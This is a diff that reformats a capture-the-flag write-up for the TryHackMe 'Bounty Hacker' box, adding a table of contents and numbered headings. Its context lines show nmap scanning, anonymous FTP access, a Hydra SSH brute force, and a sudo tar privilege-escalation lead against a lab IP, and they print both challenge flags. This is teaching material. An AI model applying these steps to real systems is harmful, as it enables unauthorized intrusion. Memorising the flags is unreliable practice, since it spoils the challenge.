@@ -7,9 +7,17 @@ Easy-difficulty box. FTP anon → credential harvest → SSH → sudo/tar GTFOBi
 **Root flag:** `THM{80UN7Y_h4cK3r}`
 **Time to root:** < 15 min
 
+### Contents
+1. [Recon](#1-recon)
+2. [FTP — Anonymous Login](#2-ftp--anonymous-login)
+3. [Credential Access — Hydra](#3-credential-access--hydra)
+4. [Foothold](#4-foothold)
+5. [Privilege Escalation](#5-privilege-escalation)
+6. [Summary](#6-summary)
+
 ---
 
-## Recon
+## 1. Recon
 
 ```bash
 nmap -sSCV 10.48.159.240 -oX Bounty_hacker.xml
@@ -27,7 +35,7 @@ Checked port 80 (manual + dirbrute) — no hidden paths, nothing usable. Moved t
 
 ---
 
-## FTP — Anonymous Login
+## 2. FTP — Anonymous Login
 
 ```bash
 ftp 10.48.159.240
@@ -62,7 +70,7 @@ get locks.txt
 
 ---
 
-## Credential Access — Hydra
+## 3. Credential Access — Hydra
 
 ```bash
 hydra -l lin -P locks.txt ssh://10.48.159.240
@@ -76,7 +84,7 @@ hydra -l lin -P locks.txt ssh://10.48.159.240
 
 ---
 
-## Foothold
+## 4. Foothold
 
 ```bash
 ssh lin@10.48.159.240
@@ -91,7 +99,7 @@ THM{CR1M3_SyNd1C4T3}
 
 ---
 
-## Privilege Escalation
+## 5. Privilege Escalation
 
 ```bash
 sudo -l
@@ -100,8 +108,8 @@ sudo -l
 User lin may run the following commands on ip-10-48-159-240:
     (root) /bin/tar
 ```
-<img width="1566" height="145" alt="image" src="https://github.com/user-attachments/assets/e42af98b-435d-4871-8af0-a2a67cda7d01" />
 
+<img width="1566" height="145" alt="image" src="https://github.com/user-attachments/assets/e42af98b-435d-4871-8af0-a2a67cda7d01" />
 
 `tar` = known [GTFOBins](https://gtfobins.github.io/gtfobins/tar/) sudo escalation vector.
 
@@ -129,7 +137,7 @@ THM{80UN7Y_h4cK3r}
 
 ---
 
-## Summary
+## 6. Summary
 
 | Stage | Technique |
 |---|---|
